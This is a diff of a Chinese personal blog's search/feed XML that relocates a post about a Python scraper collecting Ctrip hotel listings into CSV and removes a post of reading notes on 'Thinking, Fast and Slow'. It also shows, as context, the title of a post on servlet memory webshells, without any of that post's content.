class="number">0</span> <span class="keyword">else</span> <span class="string">&#x27;无&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;评分&#x27;</span>: comment_info.get(<span class="string">&#x27;commentScore&#x27;</span>, <span class="string">&#x27;无&#x27;</span>),</span><br><span class="line">            <span class="string">&#x27;评价&#x27;</span>: comment_info.get(<span class="string">&#x27;commentDescription&#x27;</span>, <span class="string">&#x27;无&#x27;</span>),</span><br><span class="line">            <span class="string">&#x27;环境&#x27;</span>: environment,</span><br><span class="line">            <span class="string">&#x27;卫生&#x27;</span>: health,</span><br><span class="line">            <span class="string">&#x27;服务&#x27;</span>: service,</span><br><span class="line">            <span class="string">&#x27;设施&#x27;</span>: facilities,</span><br><span class="line">            <span class="string">&#x27;标签&#x27;</span>: <span class="string">&#x27; | &#x27;</span>.join(tag_list),</span><br><span class="line">        &#125;</span><br><span class="line">        hotel_list.append(dit)</span><br><span class="line">        csv_writer.writerow(dit)</span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">f&quot;处理酒店数据时出错: <span class="subst">&#123;<span class="built_in">str</span>(e)&#125;</span>&quot;</span>)</span><br><span class="line">        <span class="keyword">continue</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 打印结果</span></span><br><span class="line"><span class="keyword">for</span> hotel <span class="keyword">in</span> hotel_list:</span><br><span class="line">    <span class="built_in">print</span>(hotel)</span><br></pre></td></tr></table></figure>
+
+<p>学习视频：</p>
+<p><a href="https://www.bilibili.com/video/BV1Sz421r7LY/?spm_id_from=333.337.search-card.all.click&vd_source=a3d4488494e8456375bd6d1e86850642">https://www.bilibili.com/video/BV1Sz421r7LY/?spm_id_from=333.337.search-card.all.click&amp;vd_source=a3d4488494e8456375bd6d1e86850642</a></p>
+]]></content>
+      <categories>
+        <category>课设</category>
+      </categories>
+      <tags>
+        <tag>爬虫</tag>
+      </tags>
+  </entry>
+  <entry>
     <title>内存马学习笔记（二）</title>
     <url>/2024/03/17/%E5%86%85%E5%AD%98%E9%A9%AC%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0%EF%BC%88%E4%BA%8C%EF%BC%89/</url>
     <content><![CDATA[<h1 id="内存马学习笔记（二）"><a href="#内存马学习笔记（二）" class="headerlink" title="内存马学习笔记（二）"></a>内存马学习笔记（二）</h1><h2 id="severlet内存马"><a href="#severlet内存马" class="headerlink" title="severlet内存马"></a>severlet内存马</h2><p>还是那两句话</p>
@@ -1252,107 +1353,6 @@
       <categories>
         <category>考研</category>
       </categories>
-  </entry>
-  <entry>
-    <title>思考快与慢</title>
-    <url>/2025/10/15/%E6%80%9D%E8%80%83%E5%BF%AB%E4%B8%8E%E6%85%A2/</url>
-    <content><![CDATA[<h4 id="思考快与慢"><a href="#思考快与慢" class="headerlink" title="思考快与慢"></a>思考快与慢</h4><ol>
-<li>两个概念：</li>
-</ol>
-<ul>
-<li>附条件肯定：“是，但是..”，用于挽救初步理论，但为其寻找边界</li>
-<li>附条件否定：”不是，但是…“，表示拒绝，但是某时这个理论合理</li>
-</ul>
-<ol start="2">
-<li><p>人类直觉统计并不可靠，它属于附条件否定</p>
-</li>
-<li><p>系统1：</p>
-</li>
-</ol>
-<ul>
-<li><p>快思考，无意识，即时触发</p>
-</li>
-<li><p>视觉错觉</p>
-</li>
-<li><p>记忆错觉</p>
-<ul>
-<li>反复想某个事情，大脑以为真实发生过</li>
-<li>情绪强烈时候会窄化注意力，细节偏差</li>
-<li>被后续信息”改写“原始记忆</li>
-</ul>
-</li>
-<li><p>锚点效应：人们对一个不确定的数据估计时会受之前接触的任意数字的影响</p>
-</li>
-<li><p>曝光效应：熟悉了猫猫，就会喜欢猫</p>
-</li>
-<li><p>启发法：</p>
-<table>
-<thead>
-<tr>
-<th align="left">代表性启发法</th>
-<th>根据事物与典型原型的相似度快速判断其归属</th>
-<th align="left">忽视某类事件在总体中发生的<em>客观频率</em></th>
-<th align="center">认为“害羞、严谨”的史蒂夫更像是图书管理员而非农民，但因为农民的总数远多于图书管理员，所以史蒂夫是农民</th>
-</tr>
-</thead>
-<tbody><tr>
-<td align="left">可得性启发法</td>
-<td>根据信息在脑海中浮现的容易程度来估计事件发生的可能性</td>
-<td align="left">高估<strong>生动、戏剧性事件</strong>的发生概率，低估普通事件</td>
-<td align="center">因<strong>媒体大量报道</strong>空难，而高估飞机旅行的危险性，但其实数据表明它比汽车安全得多。</td>
-</tr>
-</tbody></table>
-</li>
-<li><p>因果性直觉：大脑自动把片段连成故事</p>
-</li>
-<li><p>注意：使用高质量的纸，鲜亮的颜色，说话用简单的词汇，押韵-》会更让人信服</p>
-</li>
-</ul>
-<ol start="4">
-<li>系统2：</li>
-</ol>
-<ul>
-<li>心流模式就是进入系统2模式</li>
-<li>紧张的时候更多使用系统2</li>
-</ul>
-<ol start="5">
-<li>系统1和系统2：</li>
-</ol>
-<ul>
-<li>代替偏差：大脑是“认知吝啬鬼”，倾向于节省能量。用直觉反应的系统1，以避免调动耗能更高的理性系统2。</li>
-<li>系统1让人产生熟悉感，系统2依靠系统1的熟悉感做正误判断</li>
-<li>系统1存数据，系统2检索分析</li>
-<li>注意：开心的时候系统1更准确，但是系统2会更懒惰，要小心</li>
-</ul>
-]]></content>
-      <categories>
-        <category>学习</category>
-      </categories>
-      <tags>
-        <tag>思考快与慢</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>携程酒店数据爬虫笔记</title>
-    <url>/2025/07/11/%E6%90%BA%E7%A8%8B%E9%85%92%E5%BA%97%E6%95%B0%E6%8D%AE%E7%88%AC%E8%99%AB/</url>
-    <content><![CDATA[<h1 id="携程酒店数据爬虫笔记（附源码）"><a href="#携程酒店数据爬虫笔记（附源码）" class="headerlink" title="携程酒店数据爬虫笔记（附源码）"></a>携程酒店数据爬虫笔记（附源码）</h1><h2 id="项目概述"><a href="#项目概述" class="headerlink" title="项目概述"></a>项目概述</h2><figure class="highlight python"><table><tr><td class="code"><pre><span class="line">dp = ChromiumPage() <span class="comment"># 启动无头浏览器</span></span><br><span class="line"></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>) <span class="comment"># 监听指定API请求</span></span><br></pre></td></tr></table></figure>
-
-
-
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line">packet = dp.listen.wait() <span class="comment"># 等待目标API响应</span></span><br><span class="line"></span><br><span class="line">json_data = packet.response.body <span class="comment"># 获取原始JSON</span></span><br><span class="line"></span><br><span class="line">hotel_list_data = json_data[<span class="string">&#x27;data&#x27;</span>][<span class="string">&#x27;hotelList&#x27;</span>] <span class="comment"># 提取酒店列表</span></span><br></pre></td></tr></table></figure>
-
-<p>代码：</p>
-<figure class="highlight python"><table><tr><td class="code"><pre><span class="line"><span class="keyword">import</span> csv</span><br><span class="line"></span><br><span class="line"><span class="keyword">from</span> DrissionPage._pages.chromium_page <span class="keyword">import</span> ChromiumPage</span><br><span class="line"></span><br><span class="line">f = <span class="built_in">open</span>(<span class="string">&#x27;../database/data4.csv&#x27;</span>, mode=<span class="string">&#x27;w&#x27;</span>, encoding=<span class="string">&#x27;utf-8&#x27;</span>, newline=<span class="string">&#x27;&#x27;</span>)</span><br><span class="line">csv_writer = csv.DictWriter(f, fieldnames=[</span><br><span class="line">    <span class="string">&#x27;酒店&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;酒店图片&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;房间类型&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评论&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;价格&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;区域&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评分&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;评价&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;环境&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;卫生&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;服务&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;设施&#x27;</span>,</span><br><span class="line">    <span class="string">&#x27;标签&#x27;</span>,</span><br><span class="line">])</span><br><span class="line">csv_writer.writeheader()</span><br><span class="line"><span class="comment"># 打开浏览器</span></span><br><span class="line">dp = ChromiumPage()</span><br><span class="line"><span class="comment"># 监听数据包</span></span><br><span class="line">dp.listen.start(<span class="string">&#x27;json/fetchHotelList&#x27;</span>)</span><br><span class="line"><span class="comment"># 访问网站</span></span><br><span class="line">dp.get(<span class="string">&#x27;https://hotels.ctrip.com/hotels/list?countryId=1&amp;city=159&amp;provinceId=0&amp;checkin=2025/07/10&amp;checkout=2025/07/17&amp;optionId=159&amp;optionType=City&amp;directSearch=0&amp;display=%E5%90%89%E6%9E%97%E5%B8%82&amp;crn=1&amp;adult=2&amp;children=0&amp;searchBoxArg=t&amp;travelPurpose=0&amp;ctm_ref=ix_sb_dl&amp;domestic=1&amp;&amp;highPrice=400&amp;barCurr=CNY&amp;hotPoi=50%7C50%7C55502325&amp;sort=9&amp;lowPrice=300&amp;priceQuickFilters=4&#x27;</span>)</span><br><span class="line">    <span class="comment"># 等待并获取数据包</span></span><br><span class="line">packet = dp.listen.wait()</span><br><span class="line"><span class="comment"># 获取JSON数据</span></span><br><span class="line">json_data = packet.response.body</span><br><span class="line"><span class="comment"># 提取酒店列表</span></span><br><span class="line">hotel_list_data = json_data[<span class="string">&#x27;data&#x27;</span>][<span class="string">&#x27;hotelList&#x27;</span>]</span><br><span class="line"></span><br><span class="line">hotel_list = []</span><br><span class="line"></span><br><span class="line"><span class="comment"># 遍历每个酒店数据</span></span><br><span class="line"><span class="keyword">for</span> hotel_data <span class="keyword">in</span> hotel_list_data:</span><br><span class="line">    <span class="keyword">try</span>:</span><br><span class="line">        <span class="comment"># 获取酒店信息块</span></span><br><span class="line">        hotel_info = hotel_data[<span class="string">&#x27;hotelInfo&#x27;</span>]</span><br><span class="line">        position_info = hotel_info[<span class="string">&#x27;positionInfo&#x27;</span>]</span><br><span class="line">        comment_info = hotel_info.get(<span class="string">&#x27;commentInfo&#x27;</span>, &#123;&#125;)</span><br><span class="line"></span><br><span class="line">        room_type = <span class="string">&quot;未知&quot;</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理房间信息（取第一个房型）</span></span><br><span class="line">        room_info = &#123;&#125;</span><br><span class="line">        <span class="keyword">if</span> hotel_data.get(<span class="string">&#x27;roomInfo&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(hotel_data[<span class="string">&#x27;roomInfo&#x27;</span>]) &gt; <span class="number">0</span>:</span><br><span class="line">            room_info = hotel_data[<span class="string">&#x27;roomInfo&#x27;</span>][<span class="number">0</span>]</span><br><span class="line">            room_summary = room_info.get(<span class="string">&#x27;summary&#x27;</span>, &#123;&#125;)</span><br><span class="line">            room_type = room_summary.get(<span class="string">&#x27;saleRoomName&#x27;</span>, <span class="string">&#x27;未知&#x27;</span>)</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理用户评论</span></span><br><span class="line">        comment_title = <span class="string">&quot;&quot;</span></span><br><span class="line">        <span class="keyword">if</span> comment_info.get(<span class="string">&#x27;oneSentenceComment&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(comment_info[<span class="string">&#x27;oneSentenceComment&#x27;</span>]) &gt; <span class="number">0</span>:</span><br><span class="line">            comment_title = comment_info[<span class="string">&#x27;oneSentenceComment&#x27;</span>][<span class="number">0</span>].get(<span class="string">&#x27;tagTitle&#x27;</span>, <span class="string">&#x27;&#x27;</span>)</span><br><span class="line">        hotel_id = hotel_info[<span class="string">&#x27;summary&#x27;</span>][<span class="string">&#x27;hotelId&#x27;</span>]</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 提取酒店图片</span></span><br><span class="line">        image_urls = []</span><br><span class="line">        <span class="keyword">if</span> <span class="string">&#x27;hotelImages&#x27;</span> <span class="keyword">in</span> hotel_info <span class="keyword">and</span> <span class="string">&#x27;multiImgs&#x27;</span> <span class="keyword">in</span> hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>]:</span><br><span class="line">            <span class="keyword">for</span> img <span class="keyword">in</span> hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>][<span class="string">&#x27;multiImgs&#x27;</span>]:</span><br><span class="line">                image_urls.append(img[<span class="string">&#x27;url&#x27;</span>])</span><br><span class="line">        <span class="comment"># 拼接图片为逗号分隔的字符串</span></span><br><span class="line">        image_str = <span class="string">&quot;, &quot;</span>.join(image_urls)</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 处理各分项评分</span></span><br><span class="line">        sub_scores = comment_info.get(<span class="string">&#x27;subScore&#x27;</span>, [])</span><br><span class="line">        environment = sub_scores[<span class="number">0</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">0</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        health = sub_scores[<span class="number">1</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">1</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        service = sub_scores[<span class="number">2</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">2</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line">        facilities = sub_scores[<span class="number">3</span>][<span class="string">&#x27;number&#x27;</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sub_scores) &gt; <span class="number">3</span> <span class="keyword">else</span> <span class="string">&#x27;N/A&#x27;</span></span><br><span class="line"></span><br><span class="line">        <span class="comment"># 收集标签</span></span><br><span class="line">        tag_list = []</span><br><span class="line">        <span class="keyword">for</span> room <span class="keyword">in</span> hotel_data.get(<span class="string">&#x27;roomInfo&#x27;</span>, []):</span><br><span class="line">            <span class="keyword">for</span> tag_type <span class="keyword">in</span> [<span class="string">&#x27;advantageTags&#x27;</span>, <span class="string">&#x27;promotionTags&#x27;</span>, <span class="string">&#x27;discountTags&#x27;</span>]:</span><br><span class="line">                <span class="keyword">if</span> room.get(<span class="string">&#x27;roomTags&#x27;</span>) <span class="keyword">and</span> tag_type <span class="keyword">in</span> room[<span class="string">&#x27;roomTags&#x27;</span>]:</span><br><span class="line">                    <span class="keyword">for</span> tag <span class="keyword">in</span> room[<span class="string">&#x27;roomTags&#x27;</span>][tag_type]:</span><br><span class="line">                        tag_list.append(tag.get(<span class="string">&#x27;tagTitle&#x27;</span>, <span class="string">&#x27;&#x27;</span>))</span><br><span class="line"></span><br><span class="line">        <span class="comment"># 构建数据字典</span></span><br><span class="line">        dit = &#123;</span><br><span class="line">            <span class="string">&#x27;酒店&#x27;</span>: hotel_info[<span class="string">&#x27;nameInfo&#x27;</span>][<span class="string">&#x27;name&#x27;</span>],</span><br><span class="line">            <span class="string">&#x27;酒店图片&#x27;</span>:hotel_info[<span class="string">&#x27;hotelImages&#x27;</span>][<span class="string">&#x27;multiImgs&#x27;</span>][<span class="number">0</span>][<span class="string">&#x27;url&#x27;</span>],</span><br><span class="line">            <span class="string">&#x27;房间类型&#x27;</span>:room_type,</span><br><span class="line">            <span class="string">&#x27;评论&#x27;</span>: comment_title,</span><br><span class="line">            <span class="string">&#x27;价格&#x27;</span>: room_info.get(<span class="string">&#x27;priceInfo&#x27;</span>, &#123;&#125;).get(<span class="string">&#x27;price&#x27;</span>, <span class="string">&#x27;无&#x27;</span>) <span class="keyword">if</span> room_info <span class="keyword">else</span> <span class="string">&#x27;无&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;区域&#x27;</span>: position_info[<span class="string">&#x27;zoneNames&#x27;</span>][<span class="number">0</span>] <span class="keyword">if</span> position_info.get(<span class="string">&#x27;zoneNames&#x27;</span>) <span class="keyword">and</span> <span class="built_in">len</span>(</span><br><span class="line">                position_info[<span class="string">&#x27;zoneNames&#x27;</span>]) &gt; <span class="number">0</span> <span class="keyword">else</span> <span class="string">&#x27;无&#x27;</span>,</span><br><span class="line">            <span class="string">&#x27;评分&#x27;</span>: comment_info.get(<span class="string">&#x27;commentScore&#x27;</span>, <span class="string">&#x27;无&#x27;</span>),</span><br><span class="line">            <span class="string">&#x27;评价&#x27;</span>: comment_info.get(<span class="string">&#x27;commentDescription&#x27;</span>, <span class="string">&#x27;无&#x27;</span>),</span><br><span class="line">            <span class="string">&#x27;环境&#x27;</span>: environment,</span><br><span class="line">            <span class="string">&#x27;卫生&#x27;</span>: health,</span><br><span class="line">            <span class="string">&#x27;服务&#x27;</span>: service,</span><br><span class="line">            <span class="string">&#x27;设施&#x27;</span>: facilities,</span><br><span class="line">            <span class="string">&#x27;标签&#x27;</span>: <span class="string">&#x27; | &#x27;</span>.join(tag_list),</span><br><span class="line">        &#125;</span><br><span class="line">        hotel_list.append(dit)</span><br><span class="line">        csv_writer.writerow(dit)</span><br><span class="line">    <span class="keyword">except</span> Exception <span class="keyword">as</span> e:</span><br><span class="line">        <span class="built_in">print</span>(<span class="string">f&quot;处理酒店数据时出错: <span class="subst">&#123;<span class="built_in">str</span>(e)&#125;</span>&quot;</span>)</span><br><span class="line">        <span class="keyword">continue</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 打印结果</span></span><br><span class="line"><span class="keyword">for</span> hotel <span class="keyword">in</span> hotel_list:</span><br><span class="line">    <span class="built_in">print</span>(hotel)</span><br></pre></td></tr></table></figure>
-
-<p>学习视频：</p>
-<p><a href="https://www.bilibili.com/video/BV1Sz421r7LY/?spm_id_from=333.337.search-card.all.click&vd_source=a3d4488494e8456375bd6d1e86850642">https://www.bilibili.com/video/BV1Sz421r7LY/?spm_id_from=333.337.search-card.all.click&amp;vd_source=a3d4488494e8456375bd6d1e86850642</a></p>
-]]></content>
-      <categories>
-        <category>课设</category>
-      </categories>
-      <tags>
-        <tag>爬虫</tag>
-      </tags>
   </entry>
   <entry>
     <title>豆瓣图书爬虫学习笔记</title>
